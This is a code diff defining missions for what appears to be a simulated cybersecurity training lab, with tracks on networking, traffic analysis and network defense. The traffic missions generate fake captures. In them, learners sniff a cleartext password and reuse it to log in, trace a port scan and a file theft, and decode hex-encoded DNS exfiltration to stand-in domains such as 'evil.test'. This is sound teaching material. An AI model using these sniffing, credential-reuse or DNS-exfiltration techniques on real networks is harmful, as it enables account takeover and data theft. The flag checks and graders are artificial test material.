+      w.addHost({ name: "vault", ip: "10.3.0.10", gw: "10.3.0.1", role: "Archive data", services: [web(page("Archive", `You repaired the road. ${flag}`))] });
+      return START;
+    },
+    steps: [
+      { do: "Trace the way to the web server that works. The last hop is the server itself. How many **routers** are in between?", hint: "traceroute www   Count the lines, and leave out the last one.", ask: { accept: ["2", "two"], why: "First r1, then r2, then the server.", nope: "Count the numbered lines before the server itself." } },
+      { do: "Now trace the way to `vault`. At which router does the journey **end**?", hint: 'traceroute vault   A !N means "I know no route to that network". Answer with the name of the router on that line.', ask: { accept: ["r1", "10.1.0.1"], why: "r1 answers !N: it has no line for that network.", nope: "Look at the name on the line with !N." } },
+      { do: "Log in to that router and read its routing table. There is a line for 10.2.0.0/24, but none for 10.3.0.0/24.", hint: "ssh netadmin@r1   then   ip route", check: (p) => p.onHost("r1", /\bip r/) },
+      { do: "Both networks hang on the second router. Add the missing route, with the same next hop as the line for 10.2.0.0/24.", hint: "sudo ip route add 10.3.0.0/24 via 10.12.0.2", check: (p) => p.w.walk(p.host("r1"), "10.3.0.10", null).ok },
+      { do: "Go back to your own machine and trace the way to `vault` again.", hint: "exit   then   traceroute vault", check: (p) => p.out(/vault \(10\.3\.0\.10\)\s+\d/, /traceroute|tracepath/) },
+      submitStep("Open the archive page and submit the flag.", "curl http://10.3.0.10/")
+    ]
+  }, {
+    id: "net-trouble",
+    track: "Networking Basics",
+    level: 3,
+    time: 18,
+    title: "Bring a dead connection back to life",
+    brief: `"The internet does not work" can mean ten different things. The trick is to test from the bottom up and never skip a layer:
+
+- Is the network card switched **on**?
+- Can I reach my **gateway**?
+- Can I reach an **address** far away?
+- Can I turn a **name** into an address?
+
+The first test that fails tells you where the fault is. This machine has **three** faults, one above the other, so fixing one reveals the next.
+
+The right settings are written in \`network-card.txt\` in your home folder. The goal is to open \`http://news.tayri.lab/\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("online");
+      w.routed = true;
+      w.strictDns = true;
+      const ns = this._ns = `10.50.0.${rand(50, 59)}`;
+      attacker(w, { ip: "10.50.0.20", nicDown: [0], ns: "10.50.0.99", files: { "/home/learner/network-card.txt": mine(`Network settings for this desk
+
+address   10.50.0.20/24
+gateway   10.50.0.1
+dns       ${ns}
+
+To test beyond the gateway, ping 198.51.100.10
+`) } });
+      w.addHost({ name: "gateway", ips: ["10.50.0.1", "198.51.100.1"], role: "Router", forward: true });
+      w.addHost({ name: "ns1", ip: ns, gw: "10.50.0.1", role: "DNS server", services: [{ name: "dns", product: "BIND", version: "9.18", port: 53 }] });
+      w.addHost({ name: "news", ip: "198.51.100.10", gw: "198.51.100.1", dns: ["news.tayri.lab"], role: "Web server", services: [web(page("Tayri News", `You are back online. ${flag}`))] });
+      return START;
+    },
+    steps: [
+      { do: "Read the settings card, then start at the bottom. What **state** is the network card eth0 in?", hint: 'cat network-card.txt   then   ip link   Read the word after "state" on the eth0 line.', ask: { accept: ["down", "state down"], why: "A card that is down is like a cable that is pulled out. Nothing above it can work.", nope: 'Look at the eth0 line in ip link and find the word after "state".' } },
+      { do: "Switch the card on, and check that the gateway answers.", hint: "sudo ip link set eth0 up   then   ping -c 2 10.50.0.1", check: (p) => p.out(/64 bytes from 10\.50\.0\.1:/, /ping/) },
+      { do: "Next layer: an address far away. Ping `198.51.100.10`, which fails, and then read your routing table.", hint: 'ping -c 2 198.51.100.10   then   ip route   There is no line that starts with "default".', check: (p) => p.out(/Network is unreachable/, /ping.*198\.51\.100\.10|curl/) && p.ran(/\bip r/) },
+      { do: "Your machine knows its own street but not the way out. Add the **default route** through the gateway.", hint: "sudo ip route add default via 10.50.0.1   then   ping -c 2 198.51.100.10", check: (p) => p.out(/64 bytes from 198\.51\.100\.10/, /ping/) },
+      { do: "Addresses work now, but names do not: try `ping -c 1 news.tayri.lab`. Your machine asks the wrong DNS server. Correct `/etc/resolv.conf`.", hint: 'cat /etc/resolv.conf   then   echo "nameserver ADDRESS" | sudo tee /etc/resolv.conf   with the DNS address from the card', check: (p) => p.w.resolve("news.tayri.lab", p.host("tayri")) === "198.51.100.10" && p.w.nameservers(p.host("tayri")).includes(p._mission._ns) },
+      submitStep("All layers work. Open the news page and submit the flag.", "curl http://news.tayri.lab/")
+    ]
+  }];
+
+  // src/missions/packs/traffic.js
+  var get = (path, host, ua = "Mozilla/5.0 (X11; Linux x86_64) Firefox/140.0") => [true, `GET ${path} HTTP/1.1`, `GET ${path} HTTP/1.1\r
+Host: ${host}\r
+User-Agent: ${ua}\r
+Accept: */*\r
+\r
+`];
+  var ok = (body, type = "text/html") => [false, "HTTP/1.1 200 OK", `HTTP/1.1 200 OK\r
+Server: nginx\r
+Content-Type: ${type}\r
+Content-Length: ${body.length}\r
+\r
+${body}`];
+  var save = (w, path, cap) => w.hosts.tayri.fs.put(path, packPcap(w, cap.done()), { owner: "learner", group: "learner" });
+  var T0 = () => Math.floor(Date.now() / 1e3) * 1e3 - 72e5;
+  var sport = /* @__PURE__ */ (() => {
+    let n = 0;
+    return () => 33e3 + (n = (n + 37) % 27e3);
+  })();
+  var TRAFFIC = [{
+    id: "pkt-handshake",
+    track: "Traffic Analysis",
+    level: 1,
+    time: 14,
+    title: "Watch two machines shake hands",
+    brief: `Everything on a network travels in small **packets**. A tool like \`tcpdump\` shows them as they pass.
+
+Before two machines exchange data over TCP, they greet each other in three packets, the **three-way handshake**:
+
+- **SYN**, shown as \`[S]\`: "Can we talk?"
+- **SYN-ACK**, shown as \`[S.]\`: "Yes. Can you hear me?"
+- **ACK**, shown as \`[.]\`: "I can."
+
+Once you can read these, you can see why a connection fails without guessing.
+
+You need **two terminals**: one to watch, one to act. Open the second with **Super+Enter**. The server is \`10.10.10.20\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("handshake");
+      attacker(w);
+      this._mystery = pick(["closed", "filtered"]);
+      const h2 = w.addHost({ name: "web01", ip: "10.10.10.20", dns: ["web01.tayri.lab"], role: "Web server", services: [{ name: "nginx", site: new PageSite({ "/": { body: "<h1>Hello</h1>\n<p>The interesting part is not on this page. It is in the packets.</p>\n", headers: { "X-Lab-Flag": flag } } }) }, { name: "admin", product: "admin", version: "1", port: 8080 }, { name: "app", product: "app", version: "1", port: 9e3, active: this._mystery === "filtered" }] });
+      h2.fw.on = true;
+      h2.fw.rules = [{ act: "deny", port: "8080", from: "any" }, ...this._mystery === "filtered" ? [{ act: "deny", port: "9000", from: "any" }] : []];
+      return START;
+    },
+    steps: [
+      { do: "In one terminal, start watching traffic to and from the server. In the other, connect to port 80. Find the three packets of the handshake.", hint: "Terminal 1: sudo tcpdump -n -c 3 host 10.10.10.20   Terminal 2: nc -zv 10.10.10.20 80   The -c 3 stops after three packets.", check: (p) => p.out(/Flags \[S\][\s\S]*Flags \[S\.\][\s\S]*Flags \[\.\]/, /tcpdump/) },
+      { do: "Now knock on port **81**, where nothing is listening, and watch again. The server does answer, but with a different flag. What is between the square brackets in **its** packet?", hint: "Terminal 1: sudo tcpdump -n -c 2 port 81   Terminal 2: nc -zv 10.10.10.20 81   Look at the second packet.", ask: { accept: ["R.", "[R.]", "R", "RST", "RST-ACK"], why: 'R is for reset: "Go away, nobody is here." The port is closed, but the machine is alive.', nope: "Look at the packet that comes from 10.10.10.20.81, after the word Flags." } },
+      { do: "Port **8080** is behind a firewall. Watch what happens there. How many packets does the **server** send back?", hint: "Terminal 1: sudo tcpdump -n -c 3 port 8080   Terminal 2: nc -zv 10.10.10.20 8080   Check who sent each packet: the sender is before the > sign.", ask: { accept: ["0", "none", "zero"], why: 'Your machine asks again and again, and gets only silence. That is what "filtered" looks like on the wire.', nope: "Look at the address before the > sign on every line. Does the server ever send one?" } },
+      { do: "Use what you learned. Test port **9000** the same way. Is it `closed` or `filtered`?", hint: "Terminal 1: sudo tcpdump -n -c 2 port 9000   Terminal 2: nc -zv 10.10.10.20 9000   An [R.] back means closed. Only your own [S] packets means filtered.", ask: { accept() {
+        return this._mystery;
+      }, why: "You read that straight from the packets.", nope: "Did the server send a reset, or nothing at all?" } },
+      submitStep("tcpdump can also print what is **inside** packets. Watch port 80 with `-A` while you fetch the page with curl. The server hides a flag in a header that the page does not show.", "Terminal 1: sudo tcpdump -n -A -c 5 port 80   Terminal 2: curl http://10.10.10.20/   Look for X-Lab-Flag, then submit it.")
+    ]
+  }, {
+    id: "pkt-cleartext",
+    track: "Traffic Analysis",
+    level: 2,
+    time: 16,
+    title: "Read a password off the wire",
+    brief: `Plain **HTTP** sends everything as readable text. Anyone on the same Wi-Fi, or on any network in between, can read it. **HTTPS** wraps the same conversation in encryption (TLS).
+
+Traffic can be saved to a file, a **capture**, and studied later. You have one from a caf\xE9, taken during a security check that the caf\xE9 agreed to: \`cafe.pcap\` in your home folder.
+
+\`tcpdump -r FILE\` reads a capture instead of the live network. After it you can put a **filter**, such as \`port 80\` or \`host 10.0.0.5\`, to keep only the packets you want.`,
+    build(w) {
+      const flag = this._flag = flagFor("cleartext");
+      const pass = this._pass = strong();
+      attacker(w);
+      shopHost(w, { site: { users: [{ name: "nora", pass, role: "customer" }, { name: "admin", pass: strong(), role: "admin" }], invoices: [[1041, "nora", "89.00", "**** 4410", flag], [1042, "sam", "159.50", "**** 9034", "not yours"]], secret: "-" }, conf: { unsafe_sql: "no", check_invoice_owner: "yes", safe_downloads: "yes", escape_html: "yes", ping_tool: "off" } });
+      const me = this._victim = `192.168.50.${rand(20, 90)}`, shop = "10.10.10.20", bank = "198.51.100.200", ns = "192.168.50.1";
+      const cap = new Capture(T0());
+      let t = 0;
+      const others = [101, 114, 127, 139].map((n) => `192.168.50.${n}`);
+      for (let i = 0; i < 9; i++) {
+        const c2 = pick(others), s2 = pick([["video.example", "198.51.100.61"], ["mail.example", "198.51.100.62"], ["maps.example", "198.51.100.63"]]);
+        cap.dns(t, c2, ns, s2[0], s2[1]);
+        cap.tls(t + 40, c2, s2[1], sport(), s2[0], [700, 1400, 300, 1400]);
+        t += rand(900, 2600);
+      }
+      cap.dns(t, me, ns, "shop.tayri.lab", shop);
+      cap.tcp(t + 30, me, shop, sport(), 80, "HTTP", [get("/", "shop.tayri.lab"), ok("<h1>Outdoor gear, small batches</h1>")]);
+      t += 2e3;
+      cap.tcp(t, me, shop, sport(), 80, "HTTP", [get("/login", "shop.tayri.lab"), ok("<h1>Log in</h1>")]);
+      t += 6500;
+      const form = `user=nora&pass=${pass}`;
+      cap.tcp(t, me, shop, sport(), 80, "HTTP", [[true, "POST /login HTTP/1.1", `POST /login HTTP/1.1\r
+Host: shop.tayri.lab\r
+Content-Type: application/x-www-form-urlencoded\r
+Content-Length: ${form.length}\r
+\r
+${form}`], [false, "HTTP/1.1 302 Found", `HTTP/1.1 302 Found\r
+Location: /\r
+Set-Cookie: session=${md52(pass)}\r
+\r
+`]]);
+      t += 3e3;
+      cap.dns(t, me, ns, "bank.tayri.lab", bank);
+      cap.tls(t + 40, me, bank, sport(), "bank.tayri.lab", [540, 1400, 620, 900]);
+      t += 1500;
+      for (let i = 0; i < 4; i++) {
+        cap.tls(t, pick(others), "198.51.100.62", sport(), "mail.example", [500, 900]);
+        t += rand(500, 1500);
+      }
+      save(w, "/home/learner/cafe.pcap", cap);
+      return START;
+    },
+    steps: [
+      { do: "Open the capture and look at the first packets. Each line shows the time, then sender > receiver.", hint: "tcpdump -n -r cafe.pcap | head -20", check: (p) => p.out(/IP \d+\.\d+\.\d+\.\d+/, /tcpdump .*cafe\.pcap/) },
+      { do: "Most people in the caf\xE9 use encrypted connections (port 443). **One** machine also uses plain HTTP on port 80. What is its **IP address**?", hint: "tcpdump -n -r cafe.pcap port 80   The one that is not 10.10.10.20 (the shop) is the visitor. The last number, after the final dot, is the port.", ask: { accept() {
+        return this._victim;
+      }, why: "Everything that machine sent to the shop is readable.", nope: "It starts with 192.168.50. Leave out the port at the end." } },
+      { do: "Print the text inside those packets and find the login form being sent. What **password** did the visitor type?", hint: `tcpdump -n -A -r cafe.pcap port 80 | grep pass=   It is after "pass=".`, ask: { accept() {
+        return this._pass;
+      }, why: "No cracking and no guessing. It was simply there to read.", nope: "Look for a line with user=...&pass=... and copy what follows pass=" } },
+      { do: "Try the same with the encrypted traffic on port 443. The contents are noise now. One thing still leaks: the **name of the site**, sent before encryption starts. Which **bank** site did that visitor open?", hint: `tshark -r cafe.pcap -Y 'tls.handshake.extensions_server_name' -T fields -e ip.src -e tls.handshake.extensions_server_name`, ask: { accept: ["bank.tayri.lab", "https://bank.tayri.lab"], why: "HTTPS hides what you do on a site, but not which site you visit.", nope: 'Find the name with "bank" in it.' } },
+      submitStep("Prove the impact: log in to `http://shop.tayri.lab` as **nora** with that password, open invoice 1041, and submit the flag in its note.", `curl -i -d "user=nora&pass=PASSWORD" http://shop.tayri.lab/login   copy the session value from Set-Cookie, then   curl -b "session=VALUE" "http://shop.tayri.lab/invoice?id=1041"`)
+    ]
+  }, {
+    id: "pkt-scan",
+    track: "Traffic Analysis",
+    level: 3,
+    time: 18,
+    title: "Spot the scanner in a capture",
+    brief: `This capture, \`dmz.pcap\`, comes from the edge of a company network. Between the ordinary customers, somebody was looking for a way in, and found one.
+
+A normal visitor opens a few connections, all to the same port. A **port scan** looks different: one address sends a **SYN** to many ports, one after another, and most of them are refused.
+
+tcpdump can filter on flags. \`tcp[tcpflags] == tcp-syn\` keeps only the packets that **start** a connection. Put filters like that in single quotes. The server is \`10.10.10.20\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("scan");
+      attacker(w);
+      const srv = "10.10.10.20", bad = this._bad = `203.0.113.${rand(30, 220)}`, door = this._door = pick([8080, 8443, 9090, 8888]);
+      const cap = new Capture(T0());
+      let t = 0;
+      const good = [14, 27, 63, 88, 91].map((n) => `198.51.100.${n}`);
+      const buy = () => cap.tcp(t, pick(good), srv, sport(), 80, "HTTP", [get(pick(["/", "/products?category=bags", "/reviews", "/search?q=rope"]), "shop.tayri.lab"), ok("<h1>Tayri Gear</h1>")]);
+      for (let i = 0; i < 14; i++) {
+        buy();
+        t += rand(300, 1500);
+      }
+      const ports = [21, 22, 23, 25, 53, 80, 110, 111, 135, 139, 143, 389, 443, 445, 587, 993, 995, 1433, 1521, 2049, 3e3, 3306, 3389, 5e3, 5432, 5900, 6379, 8e3, 8080, 8443, 8888, 9090, 9200, 27017];
+      this._n = ports.length;
+      const open = [22, 80, door], sp = 51234;
+      ports.forEach((q, i) => {
+        const at = t + i * 11, C = { src: bad, dst: srv, sport: sp, dport: q, proto: "TCP" }, S = { src: srv, dst: bad, sport: q, dport: sp, proto: "TCP" };
+        cap.add(at, { ...C, flags: "S", seq: 7e3 + i });
+        if (open.includes(q)) {
+          cap.add(at + 4, { ...S, flags: "S.", seq: 9e3 + i, ack: 7001 + i });
+          cap.add(at + 8, { ...C, flags: "R", seq: 7001 + i });
+        } else cap.add(at + 4, { ...S, flags: "R.", ack: 7001 + i });
+      });
+      t += 1200;
+      for (let i = 0; i < 6; i++) {
+        buy();
+        t += rand(300, 1200);
+      }
+      cap.tcp(t, bad, srv, sport(), door, "HTTP", [get("/", "shop.tayri.lab:" + door, "curl/8.9.1"), ok('<h1>Backup console</h1><a href="/export/users.sql">export</a>')]);
+      t += 4e3;
+      cap.tcp(t, bad, srv, sport(), door, "HTTP", [get("/export/users.sql", "shop.tayri.lab:" + door, "curl/8.9.1"), ok(`-- customer accounts, exported without a login
+INSERT INTO users VALUES (1,'nora');
+INSERT INTO users VALUES (2,'sam');
+-- ${flag}
+`, "text/plain")]);
+      t += 2e3;
+      for (let i = 0; i < 8; i++) {
+        buy();
+        t += rand(300, 1500);
+      }
+      save(w, "/home/learner/dmz.pcap", cap);
+      return START;
+    },
+    steps: [
+      { do: "Count how many connections each address **starts**. Which address stands out?", hint: `tcpdump -n -r dmz.pcap 'tcp[tcpflags] == tcp-syn' | awk '{print $3}' | cut -d. -f1-4 | sort | uniq -c | sort -rn   The $3 column is the sender, and cut drops the port.`, ask: { accept() {
+        return this._bad;
+      }, why: "Dozens of connection attempts, while the customers made a few each.", nope: "It is the address with the highest count." } },
+      { do: "Look at which ports it tried. How many **different ports** did it send a SYN to?", hint: `tcpdump -n -r dmz.pcap 'src host ADDRESS and tcp[tcpflags] == tcp-syn' | awk '{print $5}' | sort -u | wc -l   The $5 column is the receiver with its port.`, ask: { accept() {
+        return String(this._n);
+      }, why: "Nobody needs that many different services within half a second.", nope: "Count each port once: sort -u removes repeats, and wc -l counts lines." } },
+      { do: "A port that is **open** answers with SYN-ACK. Three ports did. Besides 22 and 80, which one?", hint: `tcpdump -n -r dmz.pcap 'dst host ADDRESS and tcp[tcpflags] == (tcp-syn|tcp-ack)'   The port is the last number before the > sign.`, ask: { accept() {
+        return String(this._door);
+      }, why: "That is the door the scan was looking for.", nope: "Find the SYN-ACK packets the server sent to the scanner. The sender column ends with the port." } },
+      { do: "After the scan, the attacker came back to that port. What did they ask for? Give the full **path** of the file they downloaded.", hint: `tshark -r dmz.pcap -Y 'http.request && ip.src == ADDRESS' -T fields -e http.request.method -e http.request.uri`, ask: { accept: ["/export/users.sql", "users.sql", "GET /export/users.sql"], why: "A backup page without a login, on a port nobody was watching.", nope: "List the web requests that came from that address. One of them is a file." } },
+      submitStep("See what the server handed over. Read the contents of that conversation and submit the flag inside the file.", `tcpdump -n -A -r dmz.pcap 'src port PORT and dst host ADDRESS'   with the open port and the attacker's address`)
+    ]
+  }, {
+    id: "pkt-beacon",
+    track: "Traffic Analysis",
+    level: 4,
+    time: 22,
+    title: "Catch malware phoning home",
+    brief: `Malware needs orders. An infected machine contacts its controller again and again to ask "anything new?" That is a **beacon**. It is small, often encrypted, and hides in ordinary traffic.
+
+You cannot read it, but you can recognise its **rhythm**. People click at random moments. Programs run like clockwork.
+
+Stolen data often leaves through **DNS**, because almost every network lets DNS out. The malware cuts the data into pieces and asks for names like \`PIECE.evil.test\`. The attacker owns that domain, so every question lands with them.
+
+The capture is \`office.pcap\`. The office machines are \`10.60.0.x\`.`,
+    build(w) {
+      const flag = this._flag = flagFor("beacon");
+      attacker(w);
+      const sick = this._sick = `10.60.0.${rand(20, 80)}`, c2 = this._c2 = `203.0.113.${rand(30, 220)}`, gap = this._gap = pick([30, 45, 60, 90]), dom = this._dom = pick(["skyloft.test", "cloudpaw.test", "fastbyte.test"]);
+      const cap = new Capture(T0()), ns = "10.60.0.1";
+      const pcs = [101, 112, 123, 134].map((n) => `10.60.0.${n}`).concat(sick);
+      const sites = [["news.example", "198.51.100.61"], ["video.example", "198.51.100.62"], ["mail.example", "198.51.100.63"], ["docs.example", "198.51.100.64"]];
+      const total = gap * 14 * 1e3;
+      for (let i = 0; i < 46; i++) {
+        const t = rand(0, total), s2 = pick(sites), c3 = pick(pcs);
+        cap.dns(t, c3, ns, s2[0], s2[1]);
+        cap.tls(t + 40, c3, s2[1], sport(), s2[0], [rand(300, 900), rand(900, 1400), rand(200, 900), 1400]);
+      }
+      for (let i = 0; i < 14; i++) cap.tls(3e3 + i * gap * 1e3, sick, c2, sport(), "cdn-telemetry.example", [96, 64]);
+      const hex = [...`${flag}
+`].map((q) => q.charCodeAt(0).toString(16).padStart(2, "0")).join("").match(/.{1,10}/g);
+      hex.forEach((q, i) => cap.dns(gap * 5e3 + i * 1700, sick, ns, `${q}.${i}.sync.${dom}`, "203.0.113.9", "A"));
+      save(w, "/home/learner/office.pcap", cap);
+      return START;
+    },
+    steps: [
+      { do: "Get an overview first: who talks to whom?", hint: "tshark -r office.pcap -q -z conv,ip", check: (p) => p.out(/Conversation/, /tshark.*conv/) },
+      { do: "The `198.51.100.x` addresses are well-known sites that everybody uses. One outside address is contacted by **only one** machine. What is that **outside** address?", hint: `tcpdump -n -r office.pcap 'tcp[tcpflags] == tcp-syn and not dst net 198.51.100.0/24'   Read the receiver, without the port.`, ask: { accept() {
+        return this._c2;
+      }, why: "One machine, one unknown address, many small connections. That is worth a closer look.", nope: "Leave out the 10.60.0.x and 198.51.100.x addresses. One is left that is used for connections on port 443." } },
+      { do: "Look at the rhythm. The option `-ttt` shows the time since the previous packet. How many **seconds** are between two connections to that address?", hint: `tcpdump -ttt -n -r office.pcap 'dst host ADDRESS and tcp[tcpflags] == tcp-syn'   The time is hours:minutes:seconds.`, ask: { accept() {
+        return [String(this._gap), `${this._gap}s`, `${this._gap} seconds`, `${this._gap} sec`];
+      }, why: "No person clicks exactly that often, fourteen times in a row. This is a program.", nope: "Read the time on every line after the first, and turn minutes into seconds." } },
+      { do: "Which **office machine** is infected?", hint: "It is the sender in the output of your last command, without the port.", ask: { accept() {
+        return this._sick;
+      }, why: "In real life, you would now cut it off from the network.", nope: "It is the 10.60.0.x address that contacts the unknown address." } },
+      { do: "Now look at the DNS questions from that machine. Most are ordinary, but a group of them has long, strange beginnings. Which **domain** (the last two parts) do they all end in?", hint: `tshark -r office.pcap -Y 'dns.flags.response == 0 && ip.src == ADDRESS' -T fields -e dns.qry.name`, ask: { accept() {
+        return [this._dom, `sync.${this._dom}`];
+      }, why: "The strange beginnings are pieces of stolen data.", nope: "Look at the long names and take the last two parts, like something.test" } },
+      submitStep("Put the pieces back together. They are written in **hex**, two characters per letter. Join the first part of every name, decode it, and submit the flag.", `tshark -r office.pcap -Y 'dns.flags.response == 0 && dns.qry.name contains "sync"' -T fields -e dns.qry.name | cut -d. -f1 | tr -d '\\n' | xxd -r -p`)
+    ]
+  }];
+
+  // src/missions/packs/netdefense.js
+  var KEY2 = { keys: ["KEY-learner"], groups: ["sudo", "adm"] };
+  var check2 = "Run labcheck. It lists anything that is still open, and gives you the flag when all is well. Then submit it.";
+  var web2 = (text) => ({ name: "nginx", site: new PageSite({ "/": `<h1>${text}</h1>
+` }) });
+  var db = { name: "postgres", product: "PostgreSQL", version: "15.6", port: 5432, banner: "PostgreSQL 15.6\n" };
+  var NETDEFENSE = [{
+    id: "nd-firewall",
+    track: "Network Defense",
+    level: 2,
+    time: 16,
+    title: "Let in only who needs to come in",
+    brief: `A **firewall** is a doorman with a list. For every new connection it reads its rules **from top to bottom**, and the **first** rule that fits decides. If none fits, the default applies.
+
+Two mistakes happen all the time: a rule that lets in **everybody** where one machine would do, and a good rule placed **below** a bad one, where it is never reached.
+
+The database server **db01** (\`10.10.10.40\`) makes both. Only the web server **web01** (\`10.10.10.20\`) needs the database on port 5432. Only the admin network \`10.10.14.0/24\`, where you are, needs SSH.
+
+You can log in with \`ssh ops@db01\`.`,
+    build(w) {
+      this._flag = flagFor("least-access");
+      attacker(w);
+      w.addHost({ name: "web01", ip: "10.10.10.20", dns: ["shop.tayri.lab"], role: "Web server", services: [web2("Tayri Gear"), { name: "ssh" }] });
+      const h2 = w.addHost({ name: "db01", ip: "10.10.10.40", dns: ["db.tayri.lab"], role: "Database", users: { ops: KEY2 }, sudoers: ["ops ALL=(ALL) NOPASSWD: ALL"], services: [{ name: "ssh" }, db] });
+      Object.assign(h2.fw, { on: true, def: "deny", touched: true, rules: [{ act: "allow", port: "22", from: "any" }, { act: "allow", port: "5432", from: "any" }] });
+      return START;
+    },
+    audit(w) {
+      const d = "10.10.10.40", s2 = (h2, p) => w.reach(w.hosts[h2], d, p).state;
+      return [[w.hosts.db01.fw.on && w.hosts.db01.fw.def === "deny", "the firewall is on and denies by default"], [s2("web01", 5432) === "open", "web01 can reach the database, so the shop works"], [s2("tayri", 5432) !== "open", "your machine cannot reach the database"], [!w.hosts.db01.fwAllows("198.51.100.14", 5432), "outside addresses cannot reach the database"], [s2("tayri", 22) === "open", "you can still log in from the admin network"], [s2("web01", 22) !== "open" && !w.hosts.db01.fwAllows("198.51.100.14", 22), "nobody else can reach SSH"]];
+    },
+    steps: [
+      { do: "See it from the outside first. Your machine has no business with the database. Can you reach it anyway?", hint: "nmap -p 22,5432 db01", check: (p) => p.out(/5432\/tcp\s+open/, /nmap/) || p.out(/5432.*open/, /nc /) },
+      { do: "Log in to db01 and list the firewall rules. Which **rule number** opens the database to everybody?", hint: "ssh ops@db01   then   sudo ufw status numbered", ask: { accept: ["2", "[2]", "rule 2"], why: '"Anywhere" in the From column means every address in the world.', nope: "Find the line for 5432 and read the number in brackets." } },
+      { do: "First the tempting fix: add a rule that denies your admin network. Read the note that ufw prints.", hint: "sudo ufw deny from 10.10.14.0/24 to any port 5432", check: (p) => p.out(/matches first|no effect/, /ufw deny/) },
+      { do: "The new rule is never reached, because rule 2 says yes first. Do it properly: delete the rule that lets everybody in, and allow **only web01** to use port 5432.", hint: "sudo ufw delete 2   then   sudo ufw allow from 10.10.10.20 to any port 5432", check: (p) => p._mission.audit(p.w).slice(1, 4).every((r) => r[0]) },
+      { do: "Do the same for SSH: allow port 22 only from `10.10.14.0/24`. Add the new rule **before** you delete the old one, or you lock yourself out.", hint: "sudo ufw allow from 10.10.14.0/24 to any port 22   then   sudo ufw delete allow 22", check: (p) => p._mission.audit(p.w).slice(4).every((r) => r[0]) },
+      submitStep("Check the result from every side, and submit the flag.", check2)
+    ]
+  }, {
+    id: "nd-segment",
+    track: "Network Defense",
+    level: 3,
+    time: 20,
+    title: "Separate the guests from the servers",
+    brief: `In a **flat** network, everything can reach everything. One infected guest laptop, and the attacker is standing next to your database.
+
+**Segmentation** splits the network into zones, and the router between them decides what may cross. This office has three:
+
+- office \`10.30.10.0/24\` (you are \`10.30.10.5\`)
+- servers \`10.30.20.0/24\`, with **erp** at .10 and **db** at .20
+- guest Wi-Fi \`10.30.30.0/24\`
+
+Right now the router passes everything. The rules should be:
+
+- the office may open the erp web page, port 80
+- your own machine may use SSH, port 22, to anywhere
+- nothing else crosses
+
+The router is \`ssh netadmin@router\`, and a guest laptop for testing is \`ssh guest@laptop\`. On a router, \`ufw route\` controls traffic that passes **through** it.`,
+    build(w) {
+      this._flag = flagFor("segmented");
+      w.routed = true;
+      attacker(w, { ip: "10.30.10.5", gw: "10.30.10.1" });
+      const r = w.addHost({ name: "router", ips: ["10.30.10.1", "10.30.20.1", "10.30.30.1"], role: "Router", forward: true, users: { netadmin: KEY2 }, sudoers: ["netadmin ALL=(ALL) NOPASSWD: ALL"], services: [{ name: "ssh" }] });
+      Object.assign(r.fw, { on: true, def: "allow", touched: true, rdef: "allow" });
+      w.addHost({ name: "desk01", ip: "10.30.10.21", gw: "10.30.10.1", role: "Office computer" });
+      w.addHost({ name: "erp", ip: "10.30.20.10", gw: "10.30.20.1", role: "Office software", services: [web2("ERP"), { name: "ssh" }] });
+      w.addHost({ name: "db", ip: "10.30.20.20", gw: "10.30.20.1", role: "Database", services: [db, { name: "ssh" }] });
+      w.addHost({ name: "laptop", ip: "10.30.30.50", gw: "10.30.30.1", role: "Guest laptop", users: { guest: { keys: ["KEY-learner"] } }, services: [{ name: "ssh" }] });
+      return START;
+    },
+    audit(w) {
+      const s2 = (h2, ip, p) => w.reach(w.hosts[h2], ip, p).state === "open";
+      return [[s2("desk01", "10.30.20.10", 80), "the office can open the erp page"], [!s2("laptop", "10.30.20.10", 80) && !s2("laptop", "10.30.20.20", 5432) && !s2("laptop", "10.30.20.20", 22), "guests cannot reach any server"], [!s2("desk01", "10.30.20.20", 5432) && !s2("desk01", "10.30.20.10", 22), "office computers reach nothing on the servers except the erp page"], [s2("tayri", "10.30.20.20", 22) && s2("tayri", "10.30.30.50", 22), "your machine can use SSH to the servers and the laptop"], [s2("erp", "10.30.20.20", 5432), "erp can still use its database"]];
+    },
+    steps: [
+      { do: "See the problem through a guest's eyes. Log in to the guest laptop and try the database port.", hint: "ssh guest@laptop   then   nc -zv db 5432   and   exit", check: (p) => p.cmds.some((c2) => c2.host === "laptop" && /5432.*open/.test(c2.out)) },
+      { do: "Log in to the router and look at the default for traffic that passes through. It is the word before **(routed)**. What is it?", hint: "exit the laptop first, then   ssh netadmin@router   and   sudo ufw status", ask: { accept: "allow", why: "Everything that no rule mentions gets through. It should be the other way round.", nope: 'Read the "Default:" line of sudo ufw status.' } },
+      { do: "Write the exceptions first, so nobody is cut off. Let the **office network** reach the erp page, port 80.", hint: "sudo ufw route allow from 10.30.10.0/24 to 10.30.20.10 port 80", check: (p) => p.host("router").fw.froutes.some((r) => r.act === "allow" && r.from === "10.30.10.0/24" && /^10\.30\.20\.10(\/32)?$/.test(r.to) && r.port === "80") },
+      { do: "Let **your own machine** use SSH to anywhere.", hint: "sudo ufw route allow from 10.30.10.5 to any port 22", check: (p) => p.host("router").fw.froutes.some((r) => r.act === "allow" && /^10\.30\.10\.5(\/32)?$/.test(r.from) && r.port === "22") },
+      { do: "Now close everything else.", hint: "sudo ufw default deny routed", check: (p) => p.host("router").fw.rdef === "deny" && p.host("router").fw.on },
+      { do: "Be the guest once more and try the database again. Use nc and not ping: ufw lets ping through on purpose.", hint: "exit   then   ssh guest@laptop   then   nc -zv db 5432", check: (p) => p.cmds.some((c2) => c2.host === "laptop" && /5432.*timed out/.test(c2.out)) },
+      submitStep("Check all zones at once, and submit the flag. Note that erp still reaches its database: they are in the same zone, so that traffic never passes the router.", check2)
+    ]
+  }, {
+    id: "nd-arp",
+    track: "Network Defense",
+    level: 4,
+    time: 18,
+    title: "Unmask the machine in the middle",
+    brief: `On your own street, machines find each other with **ARP**: "Who has 10.40.0.1?" Whoever answers is believed. Nobody checks.
+
+An attacker can use that. Their machine keeps announcing "10.40.0.1? That is me!", and your computer starts handing it all your traffic. It quietly passes everything on, so nothing seems broken, while it reads along. This is **ARP spoofing**, a classic **man-in-the-middle** attack.
+
+Your connection feels a little slow today. Your gateway should be \`10.40.0.1\`. A list of the office equipment is in \`inventory.csv\`.`,
+    build(w) {
+      this._flag = flagFor("no-middleman");
+      w.routed = true;
+      const n = rand(60, 200), ip = this._bad = `10.40.0.${n}`;
+      attacker(w, { ip: "10.40.0.21", gw: "10.40.0.1" });
